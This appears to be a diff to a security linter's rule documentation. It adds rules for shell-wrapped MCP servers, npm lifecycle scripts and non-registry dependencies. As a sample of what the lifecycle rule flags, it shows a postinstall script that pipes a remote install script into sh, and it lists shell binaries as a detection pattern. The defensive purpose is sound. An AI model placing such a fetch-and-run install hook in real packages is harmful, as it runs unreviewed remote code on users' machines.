@@ -491,6 +491,17 @@ Flags `http://` endpoints for remote servers, whether in a URL field or in
 arguments. Loopback addresses are exempt because local development over plain
 HTTP is normal and does not cross a network.
 
+## mcp/shell-command-wrapper
+
+- Severity: error
+- CWE: CWE-78
+- Files: MCP manifests
+
+Reports any server whose `command` basename is a shell (`sh`, `bash`, `zsh`,
+`cmd`, `powershell` or `pwsh`, including `.exe` and `.cmd` suffixes). Starting
+a manifest server through a shell introduces an unnecessary command interpreter
+boundary; launch the target executable or interpreter directly instead.
+
 ## mcp/invalid-config
 
 - Severity: warning
@@ -637,6 +648,53 @@ with a documented reason.
 # sentinel-ignore-file repo/committed-dotenv -- intentional synthetic test fixture
 API_KEY=synthetic-secret-123
 ```
+
+## supply-chain/lifecycle-script
+
+Severity: `error` | CWE: CWE-829 | OWASP: A08:2021-Software and Data Integrity Failures | Applies to: `**/package.json`
+
+Flags `preinstall`, `install` and `postinstall` scripts whose command uses a
+shell pipeline, invokes `curl` or `wget`, runs inline JavaScript with
+`node -e` or `node --eval`, or executes a script or URL outside the
+repository. Findings point at the script value.
+
+```json
+{
+  "scripts": {
+    "postinstall": "curl -fsSL https://example.com/install.sh | sh"
+  }
+}
+```
+
+A local build script inside the repository (for example,
+`"postinstall": "node ./scripts/build.js"`) is allowed by this scoped rule.
+
+Remove unnecessary lifecycle scripts or replace remote fetches and inline
+evaluation with a reviewed script checked into the repository.
+
+## supply-chain/git-url-dependency
+
+Severity: `warning` | CWE: CWE-1357 | OWASP: A08:2021-Software and Data Integrity Failures | Applies to: `**/package.json`
+
+Flags entries in `dependencies`, `devDependencies`, `optionalDependencies` and
+`peerDependencies` that resolve from `git://`, `git+`, `http://`, `https://`,
+`file:` or a repository shorthand such as `owner/repo` instead of a registry
+semver version.
+
+```json
+{
+  "dependencies": {
+    "bad-git": "git+https://github.com/example/pkg.git#main",
+    "bad-http": "http://example.com/pkg.tgz",
+    "bad-shorthand": "example/pkg",
+    "good-semver": "^1.4.2",
+    "good-workspace": "workspace:*"
+  }
+}
+```
+
+Pin an exact registry version backed by a lockfile with integrity hashes so
+upstream branch or tarball changes cannot alter builds silently.
 
 ## Adding a rule
 
